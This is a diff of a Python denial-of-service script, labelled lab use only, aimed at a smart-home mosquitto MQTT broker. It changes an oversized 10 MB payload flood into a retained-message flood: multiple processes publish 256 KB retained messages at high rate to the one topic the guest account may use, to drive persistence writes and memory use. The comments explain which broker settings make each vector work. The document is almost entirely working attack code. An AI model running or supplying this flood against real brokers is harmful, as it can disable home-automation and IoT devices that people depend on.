@@ -1,26 +1,26 @@
 #!/usr/bin/env python3
-"""oversized_payload_flood.py — LAB USE ONLY. Runs on Mac, targets Pi mosquitto.
+"""retained_message_flood.py — LAB USE ONLY. Runs on Mac, targets Pi mosquitto.
 
-Vector 2/4: oversized-payload flood on an allowed topic (MQTT 3.1.1).
+Vector 3/4: retained-message / persistence-write amplification (MQTT 3.1.1).
 
-Why this bites THIS broker: `message_size_limit` is unset in mosquitto.conf
-(default 0 = unlimited), so the broker accepts arbitrarily large messages (up to
-the MQTT 256 MB cap) and must buffer each one in full before routing it.
-Publishing to smarthome/door/position — the ONE topic the guest role may publish
-to — forces the broker to handle multi-MB messages and fan them out to every
-legitimate subscriber (the door device, any dashboards).
+Why this bites THIS broker: persistence is enabled (mosquitto.conf:
+`persistence true`), so every retained publish is kept resident in RAM, written
+to the persistence DB on disk, AND replayed to every future subscriber of the
+topic. The guest role may publish to exactly ONE literal topic
+(smarthome/door/position), so this cannot spray many retained topics — but
+hammering retained updates to that one topic forces repeated persistence writes
+(disk-I/O amplification) and keeps a large retained payload permanently resident.
+Multiple processes publishing retained to the same topic multiply that write
+rate (improvement #1); they overwrite each other's retained value, which is fine
+— the cost is in the writes, not the final value.
 
-QoS 0 avoids the per-client inflight-window stall (default max_inflight 20) that
-throttles QoS 1 throughput. Each worker waits for its big message to leave the
-socket before queueing the next, so the Mac's RAM stays flat and the pressure
-lands on the broker.
+Cleanup: a retained message outlives this script. Run with CLEANUP=True to clear
+it (empty payload + retain=True).
 
-Multiprocessing (improvement #1) spreads publishers across cores/sockets.
 Password (improvement #2): $MQTT_GUEST_PASSWORD or prompted; never stored.
-Stats (improvement #4): per-process msgs/s and MB/s.
+Stats (improvement #4): per-process retained writes/s.
 Preflight (improvement #3): one MQTT 3.1.1 CONNACK check. NOTE: 3.1.1 cannot
-confirm *publish* authorization (denied publishes are silently dropped with no
-usable PUBACK code) — see the preflight note.
+confirm *publish* authorization (denied publishes are silently dropped).
 """
 
 import getpass
@@ -42,11 +42,13 @@ USER             = "guest"
 CA_FILE          = os.path.expanduser("~/mqtt-ca/ca.crt")
 
 PUB_TOPIC        = "smarthome/door/position"   # guest: publishClientSend allowed
-PROCESSES        = os.cpu_count() or 4         # publisher processes
-WORKERS_PER_PROC = 2                           # publisher threads per process
-PAYLOAD_SZ       = 10 * 1024 * 1024            # 10 MB/msg; MQTT allows up to 256 MB
+PROCESSES        = os.cpu_count() or 4         # retained-publisher processes
+WORKERS_PER_PROC = 1                           # publisher threads per process
+PAYLOAD_SZ       = 256 * 1024                  # 256 KB resident + rewritten each publish
+RATE_HZ          = 200                         # retained publishes/sec per worker
 KEEPALIVE        = 3600
-QOS              = 0                           # 0 = no inflight-window stall
+QOS              = 1
+CLEANUP          = False                       # True: clear retained, then exit
 STATS_INTERVAL   = 5
 
 
@@ -68,9 +70,8 @@ def make_client(cid, password):
 # ── PREFLIGHT (verify-once, MQTT 3.1.1) ───────────────────────────────────
 def preflight(password, pub_topic):
     """Verify TLS + authentication (CONNACK) once before launching.
-    MQTT 3.1.1 LIMITATION: publish authorization cannot be verified from the
-    client — a denied publish is silently dropped and the PUBACK carries no
-    reason code. We confirm auth and flag the gap."""
+    MQTT 3.1.1 LIMITATION: publish authorization cannot be verified (denied
+    publishes are silently dropped, no PUBACK reason code)."""
     state = {"conn": None}
     got = threading.Event()
 
@@ -110,18 +111,35 @@ def preflight(password, pub_topic):
             pass
 
 
-# ── PUBLISHER WORKER ──────────────────────────────────────────────────────
-def _pub_worker(password, stop, stats, payload):
+# ── CLEANUP (remove the retained message) ─────────────────────────────────
+def clear_retained(password):
+    c = make_client("retained-clear", password)
+    c.connect(HOSTNAME, PORT, keepalive=KEEPALIVE)
+    c.loop_start()
+    info = c.publish(PUB_TOPIC, b"", qos=QOS, retain=True)   # empty+retain = delete
+    info.wait_for_publish(timeout=10)
+    time.sleep(0.5)
+    c.loop_stop()
+    c.disconnect()
+    print(f"[cleanup] cleared retained message on {PUB_TOPIC}.",
+          file=sys.stderr, flush=True)
+
+
+# ── RETAINED-PUBLISHER WORKER ─────────────────────────────────────────────
+def _retained_worker(password, stop, stats, payload):
+    delay = 1.0 / RATE_HZ if RATE_HZ > 0 else 0
     c = None
     try:
         c = make_client("", password)
+        c.max_queued_messages_set(10)
         c.connect(HOSTNAME, PORT, keepalive=KEEPALIVE)
-        c.max_queued_messages_set(10)   # bound paho's own queue -> flat local RAM
         c.loop_start()
         while not stop.is_set():
-            info = c.publish(PUB_TOPIC, payload, qos=QOS)
+            info = c.publish(PUB_TOPIC, payload, qos=QOS, retain=True)
             info.wait_for_publish(timeout=30)
             stats["ok"] += 1
+            if delay:
+                time.sleep(delay)
     except Exception:
         stats["failed"] += 1
     finally:
@@ -133,15 +151,16 @@ def _pub_worker(password, stop, stats, payload):
                 pass
 
 
-def _run_pub(proc_index, password, stop):
+def _run_retained(proc_index, password, stop):
     signal.signal(signal.SIGINT, signal.SIG_IGN)
-    payload = b"X" * PAYLOAD_SZ          # one copy per process, shared by its threads
+    payload = b"R" * PAYLOAD_SZ
     stats = [dict(ok=0, failed=0) for _ in range(WORKERS_PER_PROC)]
     for s in stats:
-        threading.Thread(target=_pub_worker, args=(password, stop, s, payload),
+        threading.Thread(target=_retained_worker, args=(password, stop, s, payload),
                          daemon=True).start()
-    print(f"[proc {proc_index}] {WORKERS_PER_PROC} publishers -> {PUB_TOPIC} "
-          f"({PAYLOAD_SZ // (1024*1024)} MB, QoS {QOS}).", file=sys.stderr, flush=True)
+    print(f"[proc {proc_index}] {WORKERS_PER_PROC} retained-publishers -> "
+          f"{PUB_TOPIC} ({PAYLOAD_SZ // 1024} KB @ ~{RATE_HZ}/s).",
+          file=sys.stderr, flush=True)
     last_t, last_ok = time.monotonic(), 0
     while not stop.is_set():
         time.sleep(STATS_INTERVAL)
@@ -150,33 +169,41 @@ def _run_pub(proc_index, password, stop):
         now = time.monotonic()
         dt = now - last_t
         rate = (ok - last_ok) / dt if dt > 0 else 0
-        mbps = rate * PAYLOAD_SZ / (1024 * 1024)
-        print(f"[proc {proc_index}] msgs={ok} failed={f} {rate:.1f} msg/s "
-              f"{mbps:.1f} MB/s", file=sys.stderr, flush=True)
+        print(f"[proc {proc_index}] writes={ok} failed={f} {rate:.0f} writes/s",
+              file=sys.stderr, flush=True)
         last_t, last_ok = now, ok
 
 
 # ── MAIN ────────────────────────────────────────────────────────────────
 if __name__ == "__main__":
     password = get_password()
-    total = PROCESSES * WORKERS_PER_PROC
 
     print("=" * 50, file=sys.stderr, flush=True)
     print(f" Target   : {BROKER_IP} (connecting as {HOSTNAME})", file=sys.stderr, flush=True)
-    print(f" Publishers: {PROCESSES} procs x {WORKERS_PER_PROC} = {total}  -> {PUB_TOPIC}",
-          file=sys.stderr, flush=True)
-    print(f" Payload  : {PAYLOAD_SZ // (1024*1024)} MB  QoS {QOS}", file=sys.stderr, flush=True)
+    print(f" Topic    : {PUB_TOPIC}", file=sys.stderr, flush=True)
+    if CLEANUP:
+        print(" Mode     : CLEANUP (clear retained, then exit)", file=sys.stderr, flush=True)
+    else:
+        print(f" Writers  : {PROCESSES} procs x {WORKERS_PER_PROC}  "
+              f"{PAYLOAD_SZ // 1024} KB retained  QoS {QOS}  ~{RATE_HZ}/s each",
+              file=sys.stderr, flush=True)
     print("=" * 50, file=sys.stderr, flush=True)
 
     if not preflight(password, PUB_TOPIC):
         print("[ABORT] Fix network / cert / credentials.", file=sys.stderr, flush=True)
         sys.exit(1)
 
+    if CLEANUP:
+        clear_retained(password)
+        sys.exit(0)
+
     stop = Event()
-    procs = [Process(target=_run_pub, args=(i, password, stop)) for i in range(PROCESSES)]
+    procs = [Process(target=_run_retained, args=(i, password, stop)) for i in range(PROCESSES)]
     for p in procs:
         p.start()
-    print(f"[active] {total} publishers flooding. Ctrl+C to stop.", file=sys.stderr, flush=True)
+    print(f"[active] retained flood running ({PROCESSES} procs). Ctrl+C to stop. "
+          f"(retained msg persists — run CLEANUP=True to remove it)",
+          file=sys.stderr, flush=True)
     try:
         while any(p.is_alive() for p in procs):
             time.sleep(1)
